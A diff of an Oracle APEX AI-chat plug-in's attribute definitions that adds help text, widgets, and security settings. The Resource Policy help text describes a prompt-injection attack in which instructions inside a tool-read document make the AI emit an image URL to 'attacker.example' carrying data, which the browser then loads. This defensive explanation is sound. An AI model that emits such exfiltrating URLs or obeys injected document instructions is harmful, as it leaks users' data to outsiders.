@@ -89,13 +89,13 @@ customAttribute agent_run_context (
             
             <p><code>#USER_MESSAGE#</code> is <strong>not</strong> supported here (it is removed if present) &mdash; a run context scopes the run, it does not carry the prompt. Use <strong>Agent Input Mapping</strong> for that.</p>
             
-            <p>Unlike Agent Input Mapping, this is re-sent on <em>every</em> turn, not just the first. A later turn may add a key but may not change one &mdash; see <strong>Run Context Change</strong>.</p>
+            <p>Unlike Agent Input Mapping, this is re-sent on <em>every</em> turn, not just the first. A later turn may add a key but may not change one &mdash; see <strong>Run Context Drift</strong>.</p>
             
             <p>Leave blank to run unbound.</p>
             ```
     }
     examples {
-        examples: <pre>{ "contract_id": "&P10_CONTRACT_ID.", "tenant_id": "&APP_USER." }</pre>
+        examples: "<pre>{ \"contract_id\": \"&P10_CONTRACT_ID.\", \"tenant_id\": \"&APP_USER.\" }</pre>"
     }
 )
 
@@ -136,7 +136,7 @@ customAttribute auto_title (
             language model built into the user's browser.</p>
             
             <p>The title replaces the <strong>Header Title</strong> in the chat header and is
-            stored in <code>UC_AI_CHAT_MESSAGES.TITLE</code>, so you can use it in
+            stored in <code>UC_AI_AGENT_SESSIONS.TITLE</code>, so you can use it in
             your own reports. It is written once per conversation and never overwritten.</p>
             
             <p>Requires a browser with a built-in on-device model (Chrome 148 or later) that
@@ -145,8 +145,7 @@ customAttribute auto_title (
             unavailable the chat simply keeps its configured <strong>Header Title</strong> —
             no error is shown.</p>
             
-            <p>Requires the <code>SESSION_TITLE</code> column on
-            <code>UC_AI_CHAT_MESSAGES</code>. Default: <strong>No</strong>.</p>
+            <p>Requires UC AI 26.3 or later. Default: <strong>No</strong>.</p>
             ```
     }
 )
@@ -166,6 +165,9 @@ customAttribute avatar_icon (
     default {
         value: fa-robot
     }
+    help {
+        helpText: <p>The Font APEX icon shown next to the assistant&rsquo;s messages, for example <code>fa-robot</code>.</p>
+    }
 )
 
 customAttribute collect_feedback (
@@ -182,13 +184,35 @@ customAttribute collect_feedback (
             ```
             <p>Lets the user rate the conversation with a thumbs up or thumbs down. On a thumbs down they can also leave an optional comment.</p>
             
-            <p>The buttons sit quietly under the newest answer and appear on hover, so nothing is blocked and nobody is prompted. Expect only a small share of users to answer &ndash; that is the intent.</p>
+            <p>A small <strong>Was this helpful?</strong> row sits under the newest answer and is always visible, so nothing is blocked and nobody is prompted. Expect only a small share of users to answer &ndash; that is the intent.</p>
             
             <p>One rating is stored per conversation, in <code>UC_AI_AGENT_SESSIONS.FEEDBACK_RATING</code> (with <code>FEEDBACK_COMMENT</code> and <code>FEEDBACK_AT</code>), so you can report on it &mdash; for example to list the conversations people were unhappy with. <code>UC_AI_AGENTS_API.LIST_SESSIONS</code> returns all three columns.</p>
             
             <p>The user can change or withdraw their rating at any time; withdrawing also clears the comment.</p>
             
             <p>Requires UC AI 26.3 or later. Default: <strong>No</strong>.</p>
+            ```
+    }
+)
+
+customAttribute custom_widgets (
+    apexlangName: customWidgets
+    attribute: 22
+    name: Custom Widgets
+    appearance {
+        attributeGroup: @conversation
+        sequence: 220
+    }
+    help {
+        helpText:
+            ```
+            <p>Widget types that were added to the plug-in with your own code, for example a list of files or orders. Enter the type names. Separate several names with a comma.</p>
+            
+            <p>A name works only when the type is registered in the table <code>UC_AI_CHAT_WIDGET_TYPES</code> and is enabled there. The plug-in ignores all other names. A wrong name does not cause an error: that one type stays off, and the APEX debug log shows a warning with the name.</p>
+            
+            <p>Each type you enter is described to the AI in the same way as the built-in types. The user cannot enable more. The built-in types stay in the attribute <strong>Widgets</strong>.</p>
+            
+            <p>Requires the UC AI release 26.5. Default: <strong>none</strong>.</p>
             ```
     }
 )
@@ -205,11 +229,15 @@ customAttribute debug_config (
     default {
         value:
             ```
-            return q'!{
-              "show_reasoning": true,
-              "show_tools": true,
-              "show_metadata": true
-            }!';
+            -- Debug details only for developers who run the app from APEX Builder
+            if apex_application.g_edit_cookie_session_id is not null then
+              return q'!{
+                "show_reasoning": true,
+                "show_tools": true,
+                "show_metadata": true
+              }!';
+            end if;
+            return '{}';
             ```
     }
     help {
@@ -311,6 +339,9 @@ customAttribute header_title (
     default {
         value: UC AI Chat
     }
+    help {
+        helpText: <p>The title in the chat header. With <strong>Auto Generate Title</strong> switched on, the title of the conversation replaces it once one exists.</p>
+    }
 )
 
 customAttribute min_height (
@@ -324,6 +355,121 @@ customAttribute min_height (
     default {
         value: 450px
     }
+    help {
+        helpText: <p>The minimum height of the chat region as a CSS length, for example <code>450px</code> or <code>60vh</code>.</p>
+    }
+)
+
+customAttribute resource_allow_list (
+    apexlangName: resourceAllowList
+    attribute: 25
+    name: Resource Allow List
+    type: textarea
+    appearance {
+        attributeGroup: @conversation
+        sequence: 240
+    }
+    dependingOn {
+        attribute: @resource_policy/component
+        conditionType: =
+        value: allow_list
+    }
+    help {
+        helpText:
+            ```
+            <p>The origins from which an answer may load images, video and audio, in addition to the origin of the APEX page. Enter one origin per line, or separate them with commas or spaces.</p>
+            
+            <p>Only the origin of each entry is used (scheme, host and port). A path is ignored. An entry without a scheme gets <code>https://</code>. An entry that is not an address is ignored.</p>
+            ```
+    }
+    examples {
+        examples:
+            ```
+            <pre>https://static.oracle.com
+            cdn.example.com</pre>
+            ```
+    }
+)
+
+customAttribute resource_policy (
+    apexlangName: resourcePolicy
+    attribute: 24
+    name: Resource Policy
+    type: selectList
+    appearance {
+        attributeGroup: @conversation
+        sequence: 230
+    }
+    default {
+        value: same_origin
+    }
+    help {
+        helpText:
+            ```
+            <p>The addresses from which an answer may load images, video and audio.</p>
+            
+            <p>An answer of the AI is untrusted text. A document that a tool reads can contain instructions that make the AI write an image with an address such as <code>https://attacker.example/?data=...</code>. The browser loads an image without a click, so the data goes to that address. This attribute sets which addresses the browser may load.</p>
+            
+            <ul>
+              <li><strong>Data only</strong>: only <code>data:</code> addresses. The strictest value.</li>
+              <li><strong>Same origin</strong> (default): also addresses on the origin of the APEX page.</li>
+              <li><strong>Allow list</strong>: also the origins in <strong>Resource Allow List</strong>, for example a CDN that holds your static files.</li>
+              <li><strong>Any address</strong>: the earlier behaviour. Scripts are removed, but every address is loaded. Use it only when no tool reads text from outside.</li>
+            </ul>
+            
+            <p>Links stay in the answer with all values, because a link needs a click. A markdown image from an address that is not allowed is shown as a link with its text and address. Inline styles with <code>url()</code>, <code>srcset</code>, <code>&lt;style&gt;</code>, SVG and form elements are always removed, except with <strong>Any address</strong>.</p>
+            
+            <p>Requires UC AI 26.6 or later. Default: <strong>Same origin</strong>.</p>
+            ```
+    }
+
+    entry allowList (
+        sequence: 30
+        display: Allow list
+        return: allow_list
+    )
+
+    entry anyAddress (
+        sequence: 40
+        display: Any address
+        return: any
+    )
+
+    entry dataOnly (
+        sequence: 10
+        display: Data only
+        return: data_only
+    )
+
+    entry sameOrigin (
+        sequence: 20
+        display: Same origin
+        return: same_origin
+    )
+
+)
+
+customAttribute resume_latest (
+    apexlangName: resumeLatestConversation
+    attribute: 23
+    name: Resume Latest Conversation
+    type: yesNo
+    appearance {
+        attributeGroup: @conversation
+        sequence: 35
+    }
+    help {
+        helpText:
+            ```
+            <p>When the region renders without a conversation to open, it opens the latest conversation of the current user with this agent.</p>
+            
+            <p>When <strong>Agent Run Context</strong> is set, the conversation must be bound to the same value for every key of the run context. A conversation that never bound a key does not match. This gives one conversation per record: open record A and you see the conversation of record A, open record B and you see the conversation of record B, or an empty chat.</p>
+            
+            <p>The region looks at the 50 latest conversations of the user only. <strong>New chat</strong> still starts a new conversation. If <strong>Session Item</strong> holds a conversation that the user can open, that conversation is used and this attribute has no effect.</p>
+            
+            <p>Requires UC AI 26.6 or later. Default: <strong>No</strong>.</p>
+            ```
+    }
 )
 
 customAttribute run_context_drift (
@@ -336,7 +482,7 @@ customAttribute run_context_drift (
         sequence: 200
     }
     default {
-        value: ignore
+        value: error
     }
     dependingOn {
         attribute: @agent_run_context/component
@@ -359,27 +505,27 @@ customAttribute run_context_drift (
             ```
     }
 
-    entry error (
-        sequence: 10
-        display: error
-        return: error
-        help {
-            helpText: Turn refused, red banner above the composer, optimistic bubble left standing
-        }
-    )
-
-    entry ignore (
+    entry keepTheOriginalBinding (
         sequence: 30
-        display: ignore
+        display: Keep the original binding
         return: ignore
         help {
             helpText: Original binding frozen, exactly like agent_input_mapping after turn one
         }
     )
 
-    entry newSession (
+    entry refuseTheTurn (
+        sequence: 10
+        display: Refuse the turn
+        return: error
+        help {
+            helpText: Turn refused, red banner above the composer, optimistic bubble left standing
+        }
+    )
+
+    entry startANewConversation (
         sequence: 20
-        display: new_session
+        display: Start a new conversation
         return: new_session
         help {
             helpText: Fresh conversation opened and bound to the new values; session_item updated
@@ -404,8 +550,8 @@ customAttribute session_init_code (
             <p>The scheduler job runs without an APEX session, so any context the agent depends on (e.g. <code>APP_USER</code>, workspace ID, custom application contexts) must be re-established here.</p>
             <p>Item references are resolved <strong>at request time</strong> (when the APEX session is still live) and inlined into the code before it's stored. Supported syntaxes:</p>
             <ul>
-              <li><code>&APEX_ITEM.</code>: substituted natively by APEX.</li>
-              <li><code>:APEX_ITEM</code>: substituted with a quoted SQL literal of the item's value. <em>Caveat:</em> matches anywhere, including inside string literals; prefer <code>&ITEM.</code> if your code embeds <code>:</code> inside strings.</li>
+              <li><code>:APEX_ITEM</code>: substituted with a quoted SQL literal of the item's value. Use this form. <em>Caveat:</em> matches anywhere, including inside string literals.</li>
+              <li><code>&APEX_ITEM.</code>: substituted natively by APEX, as raw text into the PL/SQL code. A value that the user can change can change the code that the job runs. Use it only for values that the user cannot set.</li>
             </ul>
             ```
     }
@@ -419,7 +565,7 @@ customAttribute session_init_code (
             );
             
             -- or
-            my_ctx_package.login(&APP_USER.)
+            my_ctx_package.login(:APP_USER)
             </pre>
             ```
     }
@@ -437,13 +583,14 @@ customAttribute session_item (
     help {
         helpText:
             ```
-            <p>Optional. The name of an APEX page item that should hold the AI chat <strong>session ID</strong>.</p>
+            <p>Optional. The name of an APEX page item that holds the AI chat <strong>session ID</strong>.</p>
             <p>When set:</p>
             <ul>
-              <li>On region render, the chat will resume the session whose ID is stored in this item (if any).</li>
+              <li>When the region renders, the chat opens the conversation whose ID is in this item. It does this only when the current user owns the conversation and, if <strong>Agent Run Context</strong> is set, when the conversation is bound to the same values. Otherwise the chat opens empty and the item is cleared. A conversation of another user or of another record is never shown.</li>
               <li>When the user starts a new conversation, the new session ID is written back to this item so it survives page submissions.</li>
             </ul>
-            <p>Leave blank for ephemeral, in-memory-only sessions that reset on every page load.</p>
+            <p><strong>Security:</strong> set the Session State Protection of this item to <strong>Restricted - May not be set from browser</strong>. Then a user cannot put another conversation ID into the item with a URL or a page submit.</p>
+            <p>Leave blank for ephemeral, in-memory-only sessions that reset on every page load. To open the latest conversation of a record without an item, use <strong>Resume Latest Conversation</strong>.</p>
             ```
     }
     examples {
@@ -497,6 +644,14 @@ customAttribute thinking_animation (
     default {
         value: dots
     }
+    help {
+        helpText:
+            ```
+            <p>The animation shown while an answer is being generated: <strong>Dots</strong> (default), <strong>Braille</strong>, <strong>Plasma</strong> or <strong>Matrix</strong>.</p>
+            
+            <p>Users who prefer reduced motion see a still frame instead. Use <strong>Thinking Detail</strong> to control the text beside it.</p>
+            ```
+    }
 
     entry braille (
         sequence: 20
@@ -549,12 +704,26 @@ customAttribute thinking_detail (
         sequence: 160
     }
     default {
-        value: status
+        value: tools
+    }
+    help {
+        helpText:
+            ```
+            <p>How much text the thinking indicator shows next to the animation while an answer is being generated.</p>
+            
+            <ul>
+              <li><strong>Off</strong> &mdash; the animation alone. Screen readers still get a status announcement.</li>
+              <li><strong>Status</strong> &mdash; <code>Thinking&hellip;</code> plus the elapsed seconds.</li>
+              <li><strong>Tools</strong> (default) &mdash; also says <code>Running a tool&hellip;</code> while a tool runs. The tool name is never shown here.</li>
+            </ul>
+            
+            <p>Tool names stay off the client unless the debug flag <code>show_tools</code> is set in <strong>Debug Config</strong>.</p>
+            ```
     }
 
     entry off (
         sequence: 20
-        display: off
+        display: Off
         return: off
         help {
             helpText: Nothing — the animation alone
@@ -563,7 +732,7 @@ customAttribute thinking_detail (
 
     entry status (
         sequence: 10
-        display: status
+        display: Status
         return: status
         help {
             helpText: `Thinking…` plus elapsed seconds
@@ -572,10 +741,10 @@ customAttribute thinking_detail (
 
     entry tools (
         sequence: 30
-        display: tools
+        display: Tools
         return: tools
         help {
-            helpText: Also names the tool currently running: `Calling get_orders…`
+            helpText: Also tells a tool run apart from thinking: `Running a tool…` (never names the tool)
         }
     )
 
@@ -596,5 +765,85 @@ customAttribute welcome_message (
     default {
         value: Ask me anything...
     }
+    help {
+        helpText: <p>The first message the assistant shows in an empty conversation. Plain text.</p>
+    }
+)
+
+customAttribute widgets (
+    apexlangName: widgets
+    attribute: 21
+    name: Widgets
+    type: checkboxes
+    appearance {
+        attributeGroup: @conversation
+        sequence: 210
+    }
+    help {
+        helpText:
+            ```
+            <p>Lets the AI show a small widget inside its answer instead of only text. Check the widget types you want to allow. Leave all boxes empty to keep answers as plain text.</p>
+            
+            <ul>
+            <li><strong>Stat card</strong>: one key figure with a label, unit, change and trend.</li>
+            <li><strong>Status</strong>: a notice with a level (ok, info, warn, error), a title and an optional text.</li>
+            <li><strong>Key value</strong>: a short list of label and value pairs.</li>
+            <li><strong>Table</strong>: rows from a tool result (at most 50 rows).</li>
+            <li><strong>Chart</strong>: a bar or line chart from a tool result (at most 200 points).</li>
+            </ul>
+            
+            <p>The server checks every widget. It keeps only known keys and bounded values. A widget that fails the check stays in the answer as text, and the turn does not fail. Table and chart data comes from the tool results of the same answer, so the AI does not retype the rows.</p>
+            
+            <p>Only the types you check here are described to the AI. The user cannot enable more. Types you added with your own code go in <strong>Custom Widgets</strong>.</p>
+            
+            <p>Requires the UC AI release 26.5. Default: <strong>none</strong>.</p>
+            ```
+    }
+
+    entry chart (
+        sequence: 50
+        display: Chart
+        return: chart
+        help {
+            helpText: A bar or line chart from a tool result (at most 200 points)
+        }
+    )
+
+    entry keyValue (
+        sequence: 30
+        display: Key value
+        return: key_value
+        help {
+            helpText: A short list of label and value pairs
+        }
+    )
+
+    entry statCard (
+        sequence: 10
+        display: Stat card
+        return: stat_card
+        help {
+            helpText: One key figure with a label, unit, change and trend
+        }
+    )
+
+    entry status (
+        sequence: 20
+        display: Status
+        return: status
+        help {
+            helpText: A notice with a level (ok, info, warn, error), a title and an optional text
+        }
+    )
+
+    entry table (
+        sequence: 40
+        display: Table
+        return: table
+        help {
+            helpText: Rows from a tool result (at most 50 rows, 12 columns)
+        }
+    )
+
 )
 
